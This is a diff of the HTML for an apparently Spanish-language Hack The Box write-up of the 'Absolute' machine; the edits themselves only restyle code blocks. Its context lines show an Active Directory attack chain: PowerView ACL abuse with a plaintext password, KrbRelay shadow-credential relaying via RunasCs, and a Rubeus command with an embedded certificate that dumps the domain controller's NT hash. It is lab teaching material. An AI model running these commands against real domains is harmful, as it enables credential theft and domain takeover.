@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -437,7 +436,7 @@ test.exe: PE32+ executable (GUI) x86-64 (stripped to external PDB), for MS Windo
 </code></pre></div></div><br>
 
 <p class="plain-text">Pasamos el <code class="language-plaintext highlighter-rouge">exe</code> a una máquina <code class="language-plaintext highlighter-rouge">windows</code> para poder ejecutarlo sin embargo al hacerlo este no devuelve ningun tipo de <code class="language-plaintext highlighter-rouge">output</code>, panel de ayuda ni errores</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\pc1\Desktop> </span><span class="am">.\test.exe  </span><span class="p">
 PS C:\Users\pc1\Desktop></span>
 </code></pre></div></div><br>
@@ -490,7 +489,7 @@ INFO: Compressing output into 20230518210834_bloodhound.zip</span>
 <a href="/hackthebox/absolute/5.png" target="_blank"><div><p><img src="/hackthebox/absolute/5.png"></p></div></a>
 
 <p class="plain-text">Hay diferentes formas de hacerlo, iniciemos con <code class="language-plaintext highlighter-rouge">powershell</code> importando el modulo <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1s">PowerView.ps1</a> y <code class="language-plaintext highlighter-rouge">ActiveDirectory</code>, ademas definimos la credencial de <code class="language-plaintext highlighter-rouge">m.lovegod</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\pc1\Desktop> </span><span class="am">Import-Module</span><span class="p"> .\PowerView.ps1
 PS C:\Users\pc1\Desktop> </span><span class="am">Import-Module </span><span class="p">ActiveDirectory
 PS C:\Users\pc1\Desktop> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">"AbsoluteLDAP2022!" </span><span class="c1">-AsPlainText -Force</span><span class="p">
@@ -499,7 +498,7 @@ PS C:\Users\pc1\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora le damos privilegios <code class="language-plaintext highlighter-rouge">All</code> a m.lovegod sobre <code class="language-plaintext highlighter-rouge">Network Audit</code> modificando el ACL, despues agregamos al usuario <code class="language-plaintext highlighter-rouge">m.lovegod</code> al grupo ya que no es parte de el</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\pc1\Desktop> </span><span class="am">Add-DomainObjectAcl </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-TargetIdentity </span><span class="am">"Network Audit" </span><span class="c1">-Rights </span><span class="p">All </span><span class="c1">-PrincipalIdentity </span><span class="az">"m.lovegod" </span><span class="c1">-DomainController </span><span class="p">dc.absolute.htb  
 PS C:\Users\pc1\Desktop> </span><span class="am">Add-ADPrincipalGroupMembership </span><span class="c1">-Identity </span><span class="az">"m.lovegod" </span><span class="c1">-MemberOf </span><span class="az">"Network Audit" </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Server </span><span class="p">dc.absolute.htb
 PS C:\Users\pc1\Desktop></span>
@@ -578,7 +577,7 @@ Error: Exiting with code 1</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos utilizar ese <code class="language-plaintext highlighter-rouge">ticket</code> para autenticarnos pero antes necesitamos configurar un <code class="language-plaintext highlighter-rouge">realm</code> para <code class="language-plaintext highlighter-rouge">ABSOLUTE.HTB</code> con sus parametros en el <code class="language-plaintext highlighter-rouge">/etc/krb5.conf</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="ini"><div class="highlight"><pre class="highlight">
 <code><span class="p">[realms]
 	ABSOLUTE.HTB = {
 		kdc = dc.absolute.htb
@@ -611,7 +610,7 @@ PS C:\Users\winrm_user\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En este caso explotaremos un <code class="language-plaintext highlighter-rouge">KrbRelay</code>, para hacerlo antes necesitaremos <a href="https://github.com/cube0x0/KrbRelay">KrbRelay.exe</a> y <a href="https://github.com/GhostPack/Rubeus">Rubeus.exe</a>, que se pueden compilar con <code class="language-plaintext highlighter-rouge">Visual Studio</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\winrm_user\Documents> </span><span class="am">upload </span><span class="p">KrbRelay.exe
 </span><span class="az">
 Info: Uploading KrbRelay.exe
@@ -632,7 +631,7 @@ PS C:\Users\winrm_user\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ejecutamos KrbRelay bajo el spn <code class="language-plaintext highlighter-rouge">ldap/dc.absolute.htb</code> y el <a href="https://github.com/ohpe/juicy-potato/blob/master/CLSID/Windows_10_Pro/README.md">clsid</a> que corresponde a <code class="language-plaintext highlighter-rouge">TrustedInstaller</code>, usamos el parametro <code class="language-plaintext highlighter-rouge">-shadowcred</code> para ver las credenciales</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\winrm_user\Documents> </span><span class="am">.\KrbRelay.exe </span><span class="c1">-spn </span><span class="p">ldap/dc.absolute.htb </span><span class="c1">-clsid</span><span class="az"> "{752073A1-23F2-4396-85F0-8FDB879ED0ED}" </span><span class="c1">-shadowcred</span><span class="p">
 [*] Relaying context: absolute.htb\DC$
 [*] Rewriting function table
@@ -652,7 +651,7 @@ PS C:\Users\winrm_user\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nos devuelve un error, esto es debido a que no estamos bajo una <code class="language-plaintext highlighter-rouge">sesión</code> interactiva en la cual se almacenan las <code class="language-plaintext highlighter-rouge">credenciales</code> en memoria a diferencia de este contexto</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\winrm_user\Documents> </span><span class="am">qwinsta </span><span class="p">
 qwinsta.exe : No session exists for *
     + CategoryInfo          : NotSpecified: (No session exists for *:String) [], RemoteException  
@@ -661,7 +660,7 @@ PS C:\Users\winrm_user\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para solucionar este error podemos hacer uso de <a href="https://github.com/antonioCoco/RunasCs">RunasCs</a> e iniciar una sesión como otro usuario, para ello primero subimos el archivo <code class="language-plaintext highlighter-rouge">ps1</code> y lo importamos en powershell</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\winrm_user\Documents> </span><span class="am">upload </span><span class="p">Invoke-RunasCs.ps1
  </span><span class="az">
 Info: Uploading Invoke-RunasCs.ps1 to C:\Users\winrm_user\Documents\Invoke-RunasCs.ps1  
@@ -675,14 +674,14 @@ PS C:\Users\winrm_user\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al intentar ejecutar comandos como <code class="language-plaintext highlighter-rouge">m.lovegod</code> nos devuelve <code class="language-plaintext highlighter-rouge">Wrong Credentials</code>, esto es por la <code class="language-plaintext highlighter-rouge">limitacion</code> que sabemos que tiene y el tipo de autenticacion</a>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\winrm_user\Documents> </span><span class="am">Invoke-RunasCs </span><span class="p">m.lovegod AbsoluteLDAP2022! qwinsta  
 [-] RunasCsException: Wrong Credentials. LogonUser failed with error code: 1327
 PS C:\Users\winrm_user\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al usar el tipo de inicio de sesión <code class="language-plaintext highlighter-rouge">9</code> es como si usaramos el parametro <code class="language-plaintext highlighter-rouge">/netonly</code> en <code class="language-plaintext highlighter-rouge">runas.exe</code>, no cambiamos de usuario pero ya estamos dentro de una <code class="language-plaintext highlighter-rouge">sesion</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\winrm_user\Documents> </span><span class="am">Invoke-RunasCs </span><span class="p">m.lovegod AbsoluteLDAP2022! -l 9 qwinsta  
  SESSIONNAME       USERNAME                 ID  STATE   TYPE        DEVICE
 >services                                    0  Disc
@@ -691,7 +690,7 @@ PS C:\Users\winrm_user\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ejecutamos nuevemente <code class="language-plaintext highlighter-rouge">KrbRelay</code> nuevamente pero bajo el contexto de la sesión con <code class="language-plaintext highlighter-rouge">RunasCs</code> y parece que sale bien ya que nos genera el <code class="language-plaintext highlighter-rouge">certificado</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\winrm_user\Documents> </span><span class="am">Invoke-RunasCs </span><span class="p">m.lovegod AbsoluteLDAP2022! -l 9 </span><span class="az">"C:\Users\winrm_user\Documents\KrbRelay.exe -spn ldap/dc.absolute.htb -clsid {752073A1-23F2-4396-85F0-8FDB879ED0ED} -shadowcred" </span><span class="p">
 [*] Relaying context: absolute.htb\DC$
 [*] Rewriting function table
@@ -721,7 +720,7 @@ PS C:\Users\winrm_user\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al final se nos muestra un comando de <code class="language-plaintext highlighter-rouge">Rubeus</code> donde hace uso del certificado junto con el parametro <code class="language-plaintext highlighter-rouge">/getcredentials</code> para dumpear la credencial de la maquina <code class="language-plaintext highlighter-rouge">DC$</code> al ejecutar el comando además de crearnos un <code class="language-plaintext highlighter-rouge">TGT</code> como DC$ nos muestra el hash <code class="language-plaintext highlighter-rouge">NT</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\winrm_user\Documents> </span><span class="am">.\Rubeus.exe </span><span class="p">asktgt /user:DC$ /certificate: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 /password:</span><span class="az">"7014f9a7-01c9-4c8e-bad1-5e4996f5aa40"</span><span class="p"> /getcredentials /show
 
    ______        _
